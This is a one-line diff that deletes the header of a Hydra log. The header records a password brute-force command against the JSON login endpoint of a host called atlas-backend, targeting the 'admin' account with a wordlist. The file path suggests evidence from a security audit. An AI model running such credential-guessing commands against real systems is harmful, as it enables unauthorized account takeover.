@@ -1,1 +1,0 @@
-# Hydra v9.7 run at 2026-12-12 19:29:18 on atlas-backend http-post-form (hydra -l admin -P /tmp/claves.txt -s 4000 -t 4 -f -o /auditoria/evidencias/03-explotacion/02-hydra-login.txt atlas-backend http-post-form /autenticacion/login:{"nombre_usuario"\:"^USER^","password"\:"^PASS^"}:F=Credenciales:H=Content-Type\: application/json)
